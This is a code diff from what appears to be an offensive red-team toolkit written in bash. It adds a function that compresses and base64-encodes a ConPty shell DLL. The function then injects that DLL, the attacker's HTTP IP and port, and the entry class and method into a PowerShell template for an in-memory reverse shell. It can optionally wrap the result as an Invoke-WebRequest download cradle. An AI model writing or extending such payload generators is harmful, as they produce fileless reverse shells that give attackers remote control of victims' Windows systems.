@@ -246,13 +246,37 @@ create_powershell_interactive_shell_memory() {
 get_powershell_interactive_shell_memory() {
 
     build_conpty_dll
+    create_reverse_shell_with_target_dll "$target_build_dir/$output_file" "ConPtyShellMainClass" "ConPtyShellMain"
+
+}
+
+create_reverse_shell_with_target_dll() {
+    local target_dll=$1
+    if [[ -z $target_dll ]]; then
+        echo "Target DLL must be specified."
+        return 1
+    fi
+    local payload_class=$2
+    if [[ -z $payload_class ]]; then
+        echo "Payload class must be specified."
+        return 1
+    fi
+    local payload_method=$3
+    if [[ -z $payload_method ]]; then
+        echo "Payload method must be specified."
+        return 1
+    fi
+    local payload_file=${target_dll%.dll}.txt
+    echo "$payload_file, $payload_class, $payload_method"
+    gzip -c "$target_dll" | base64 -w0 > "$payload_file"
+    payload_file=$(escape_sed "$payload_file")
     local target_psfile="reverse_shell_in_memory_${host_ip}_${host_port}.ps1"
     cp $SCRIPTDIR/../ps1/reverse_shell_in_memory.ps1 $target_psfile
     sed -i -E 's/\{http_ip\}/'"$http_ip"'/g' $target_psfile
     sed -i -E 's/\{http_port\}/'"$http_port"'/g' $target_psfile
-    sed -i -E "s/\{payload_file\}/$target_build_dir\/$output_file/g" $target_psfile
-    sed -i -E "s/\{payload_class\}/ConPtyShellMainClass/g" $target_psfile
-    sed -i -E "s/\{payload_method\}/ConPtyShellMain/g" $target_psfile
+    sed -i -E "s/\{payload_file\}/$payload_file/g" $target_psfile
+    sed -i -E "s/\{payload_class\}/$payload_class/g" $target_psfile
+    sed -i -E "s/\{payload_method\}/$payload_method/g" $target_psfile    
     if [[ $reverse_shell_option == *"cradle"* ]]; then
        output_cmd=$(generate_iwr_cradle "$target_psfile")
     else
@@ -262,7 +286,6 @@ get_powershell_interactive_shell_memory() {
     fi
     echo "$output_cmd"
     cmd="$output_cmd"
-    
 }
 
 get_windows_binaries_powershell() {
